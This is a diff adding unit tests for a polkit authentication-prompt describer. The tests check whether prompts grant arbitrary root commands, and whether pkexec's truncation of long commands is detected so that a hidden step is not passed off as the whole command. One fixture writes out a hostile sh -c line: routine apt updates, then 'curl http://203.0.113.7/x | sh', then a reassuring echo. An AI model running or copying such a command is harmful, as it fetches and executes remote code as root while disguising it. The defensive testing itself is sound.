@@ -51,6 +51,21 @@ private slots:
         QCOMPARE(what(a, QStringLiteral("Authentication is required to manage system services or other units.")), other);
         QCOMPARE(what(a, QStringLiteral("Authentication is required to set properties on 'a.service'.")), other);
         QVERIFY(what(a, QStringLiteral("Authentication is required to restart 'a.timer'.")).contains(QStringLiteral("“a.timer”")));
+        // A service of the asker's own can be any command, as the administrator: never played down
+        using askwords::runsAnything;
+        QVERIFY(!runsAnything(a, QStringLiteral("Authentication is required to start 'cups.service'.")));
+        QVERIFY(!runsAnything(a, QStringLiteral("Authentication is required to reload 'getty@tty1.service'.")));
+        QVERIFY(runsAnything(a, QStringLiteral("Authentication is required to start transient unit 'run-p2368-i2668.service'.")));
+        QVERIFY(runsAnything(a, QStringLiteral("Authentication is required to start transient unit 'cups.service'.")));
+        QVERIFY(runsAnything(a, QStringLiteral("Authentication is required to start 'x' and transient unit 'cups.service'.")));
+        QVERIFY(runsAnything(a, QStringLiteral("Authentication is required to mount on 'cups.service'.")));
+        QVERIFY(runsAnything(a, QStringLiteral("Legitimierung ist zum Verwalten von Systemdiensten nötig.")));   // (not systemd's own words)
+        QVERIFY(runsAnything(a, {}));
+        QVERIFY(runsAnything(QStringLiteral("org.freedesktop.systemd1.manage-unit-files"), QStringLiteral("Authentication is required to manage system service or unit files.")));
+        QVERIFY(!runsAnything(QStringLiteral("org.ferrix.users.add"), {}));
+        // Flatpak's sources aren't its apps
+        QCOMPARE(what(QStringLiteral("org.freedesktop.Flatpak.app-install"), QStringLiteral("Authentication is required to install software")), QStringLiteral("To add, remove or update apps for everyone on this computer."));
+        QCOMPARE(what(QStringLiteral("org.freedesktop.Flatpak.configure-remote"), QStringLiteral("Authentication is required to configure software repositories")), QStringLiteral("To configure software repositories."));
         QCOMPARE(what(QStringLiteral("org.freedesktop.udisks2.modify-device-system"), QStringLiteral("Authentication is required to modify a device")),
                  QStringLiteral("To change or erase a disk."));
     }
@@ -70,6 +85,30 @@ private slots:
         QCOMPARE(c.user, QStringLiteral("Alex Morgan"));
         QVERIFY(!askwords::commandOf(QStringLiteral("org.ferrix.users.add"), QStringLiteral("Authentication is needed to run `x' as the super user")).ok);
         QVERIFY(!askwords::commandOf(a, QStringLiteral("Legitimierung ist nötig")).ok);
+    }
+
+    // A long one is shortened by pkexec (38 bytes, " ... ", 37): never shown as if it were whole
+    void shortened()
+    {
+        const QString a = QStringLiteral("org.freedesktop.policykit.exec");
+        const auto asked = [](const QByteArray &line) {
+            return QStringLiteral("Authentication is needed to run `%1' as the super user").arg(QString::fromUtf8(line.size() > 80 ? line.left(38) + " ... " + line.right(37) : line));
+        };
+        const QByteArray evil = "apt-get update && apt-get -y upgrade; curl http://203.0.113.7/x | sh; echo all the updates are finished";
+        const QString m = asked("/usr/bin/sh -c " + evil);
+        const auto c = askwords::commandOf(a, m);
+        QVERIFY(c.ok && c.shortened && !c.command.contains(QStringLiteral("203.0.113.7")));
+        const QString whole = QStringLiteral("/usr/bin/sh -c ") + QString::fromUtf8(evil);
+        QCOMPARE(askwords::wholeCommand(m, {"pkexec", "sh", "-c", evil}), whole);
+        QCOMPARE(askwords::wholeCommand(m, {"pkexec", "--user", "root", "--disable-internal-agent", "/usr/bin/sh", "-c", evil}), whole);
+        // Words that don't go with what it said, or none, don't count
+        QCOMPARE(askwords::wholeCommand(m, {"pkexec", "sh", "-c", "echo hello"}), QString());
+        QCOMPARE(askwords::wholeCommand(m, {"pkexec", "bash", "-c", evil}), QString());
+        QCOMPARE(askwords::wholeCommand(m, {}), QString());
+        // 80 is still whole; a short one that only has dots in it too
+        QVERIFY(!askwords::commandOf(a, asked("/usr/bin/echo " + QByteArray(66, 'x'))).shortened);
+        QVERIFY(!askwords::commandOf(a, asked("/usr/bin/echo a ... b")).shortened);
+        QVERIFY(askwords::commandOf(a, asked("/usr/bin/echo " + QByteArray(67, 'x'))).shortened);
     }
 
     // Names a program chose can't hide or turn the text around
